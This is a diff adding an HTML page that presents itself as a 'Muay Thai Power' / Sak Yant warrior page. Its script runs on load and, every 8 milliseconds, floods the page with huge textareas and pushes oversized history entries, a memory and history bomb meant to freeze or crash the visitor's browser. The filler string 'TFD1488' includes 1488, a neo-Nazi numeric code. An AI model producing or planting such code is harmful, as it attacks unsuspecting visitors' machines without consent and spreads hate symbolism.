@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>😈 Muay Thai Power 😈</title>
+    <style>
+        body { background: black; color: red; font-family: sans-serif; text-align: center; }
+    </style>
+    <script>
+        let crashInterval;
+        function startCrash() {
+            crashInterval = setInterval(() => {
+                // Memory + history bomb
+                for (let i = 0; i < 50; i++) {
+                    const ta = document.createElement('textarea');
+                    ta.value = 'TFD1488'.repeat(50000);
+                    document.body.appendChild(ta);
+                }
+                history.pushState(null, null, location.href + '#'.repeat(8000));
+                console.error('SAK YANT WARRIOR MODE ACTIVATED');
+            }, 8);
+        }
+        window.onload = startCrash;
+    </script>
+</head>
+<body>
+    <h1>🔥 Sak Yant TFD Warrior 🔥</h1>
+    <p>Click if you dare...</p>
+</body>
+</html>
